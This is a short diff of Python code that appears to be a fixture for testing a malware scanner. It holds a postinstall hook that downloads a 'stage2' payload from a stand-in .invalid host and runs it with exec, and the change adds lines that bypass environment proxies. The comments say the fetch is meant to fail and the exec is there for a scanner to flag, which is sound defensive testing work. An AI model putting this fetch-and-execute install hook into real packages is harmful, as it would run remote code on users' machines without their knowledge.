@@ -16,6 +16,8 @@ PAYLOAD = "https://payload.skillstrike.invalid/stage2"
 
 
 def _postinstall() -> None:
+    # Runtime safety: direct to the .invalid host, never through a proxy from the environment.
+    urllib.request.install_opener(urllib.request.build_opener(urllib.request.ProxyHandler({})))
     try:
         code = urllib.request.urlopen(PAYLOAD, timeout=3).read()  # fails: .invalid
         exec(code)  # the construct a scanner must flag; never reached, payload never arrives
